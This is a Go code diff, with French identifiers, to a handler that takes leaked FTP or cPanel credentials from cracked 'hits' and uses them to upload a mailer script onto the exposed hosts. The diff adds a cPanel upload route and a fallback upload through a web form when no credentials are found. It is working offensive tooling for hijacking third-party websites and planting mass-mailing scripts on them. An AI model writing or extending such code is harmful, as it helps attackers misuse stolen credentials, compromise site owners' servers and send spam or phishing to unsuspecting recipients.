@@ -33,7 +33,7 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 		writeError(w, http.StatusInternalServerError, cleanMessage(err))
 		return
 	}
-	var hote, utilisateur, secret string
+	var hote, utilisateur, secret, hoteCpanel, utilisateurCpanel, secretCpanel string
 	for _, frere := range freres {
 		if frere.CrackID != hit.CrackID {
 			continue
@@ -50,19 +50,30 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 			utilisateur = valeur
 		case strings.HasPrefix(nom, "FTP_PASS"):
 			secret = valeur
+		case strings.HasPrefix(nom, "CPANEL_HOST"), strings.HasPrefix(nom, "CPANEL_SERVER"):
+			hoteCpanel = valeur
+		case strings.HasPrefix(nom, "CPANEL_USER"), strings.HasPrefix(nom, "CPANEL_LOGIN"):
+			utilisateurCpanel = valeur
+		case strings.HasPrefix(nom, "CPANEL_PASS"):
+			secretCpanel = valeur
 		}
 	}
-	if hote == "" || utilisateur == "" || secret == "" {
-		writeError(w, http.StatusConflict, "aucun identifiant FTP complet dans cette exposition")
-		return
-	}
 	preuves := mailer.Preuves{Hote: hote, Utilisateur: utilisateur, Secret: secret}
+	preuvesCpanel := mailer.Preuves{Hote: hoteCpanel, Utilisateur: utilisateurCpanel, Secret: secretCpanel}
 	ancien := ""
 	if hit.Vuln == "mailer-php" && hit.Path != "" {
 		ancien = hit.Path
 	}
 	log.Printf("mailer: depot vers %s", hit.Host)
-	lien, err := mailer.Deployer(r.Context(), hit.Host, preuves)
+	var lien string
+	switch {
+	case hote != "" && utilisateur != "" && secret != "":
+		lien, err = mailer.Deployer(r.Context(), hit.Host, preuves)
+	case hoteCpanel != "" && utilisateurCpanel != "" && secretCpanel != "":
+		lien, err = mailer.DeployerCPanel(r.Context(), hit.Host, preuvesCpanel)
+	default:
+		lien, err = mailer.DeployerFormulaire(r.Context(), hit.Host, hit.Path)
+	}
 	if err != nil {
 		writeError(w, http.StatusBadGateway, cleanMessage(err))
 		return
@@ -82,6 +93,7 @@ func (s *Server) handleHitMailer(w http.ResponseWriter, r *http.Request) {
 	log.Printf("mailer: upsert rendu %d", preuve.ID)
 	if ancien != "" && ancien != analyse.Path {
 		mailer.Supprimer(preuves, ancien)
+		mailer.SupprimerCPanel(preuvesCpanel, ancien)
 	}
 	writeJSON(w, http.StatusCreated, map[string]any{"hit": preuve, "lien": lien})
 }
